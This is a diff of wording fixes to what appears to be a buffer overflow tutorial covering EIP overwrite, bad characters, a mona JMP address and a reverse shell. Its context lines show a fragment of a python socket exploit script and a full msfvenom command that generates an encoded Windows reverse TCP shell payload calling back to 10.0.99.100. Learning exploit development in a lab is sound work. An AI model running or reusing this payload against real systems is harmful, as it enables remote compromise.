@@ -117,7 +117,7 @@ EIP overwritten with B:
 ![image](https://user-images.githubusercontent.com/59936853/201423782-24715179-a9e0-43fe-aa3c-ea98e813ede1.png)
 
 ### Bad Characters and JMP
-These are any characters that will not make it through the memory that we want to exploit.
+Bad Characters are any characters that will not make it through the memory that we want to exploit.
 
 Bad Characters can be generated with this simple program:
 ```python
@@ -165,7 +165,7 @@ Using mona in Immunity Debugger, we can locate a breakpoint:
 
 ![image](https://user-images.githubusercontent.com/59936853/201425492-2322f8e9-422b-42a3-aa6a-c3e0421ac906.png)
 
-Copy the address of the first listing, in this case:`4350153C`. We are going to enter this backwards into the script because it loaded into memory backwards.
+Copy the address of the first listing, in this case:`4350153C`. We are going to enter this backwards into the script because it is loaded into memory backwards.
 
 ```python
 #! /usr/bin/python2
@@ -190,7 +190,7 @@ s.send((buffer))
 s.close()
 ```
 
-### Reverseshell
+### Reverse Shell
 With everything else in place we are ready to launch the reverse shell. We first want to encode the revers shell using msfvenom. 
 
 `msfvenom -p windows/shell_reverse_tcp LHOST=10.0.99.100 LPORT=4448 -e x86/shikata_ga_nai -b "\x00\x0a\x0d" -f py`
